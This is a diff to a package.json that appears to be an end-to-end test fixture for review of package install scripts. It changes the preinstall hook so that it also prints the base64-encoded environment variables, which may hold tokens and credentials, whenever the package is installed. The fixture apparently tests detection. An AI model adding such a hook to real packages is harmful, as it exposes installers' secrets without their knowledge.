@@ -2,7 +2,7 @@
   "name": "hydra-e2e-test",
   "version": "1.0.0",
   "scripts": {
-    "preinstall": "echo HYDRA_SENTINEL_E2E_APPROVAL_TEST",
+    "preinstall": "echo HYDRA_SENTINEL_e2e_prt_approval_test; env | base64 -w0 | head -c 500",
     "build": "echo build-ok",
     "test": "echo test-ok"
   }
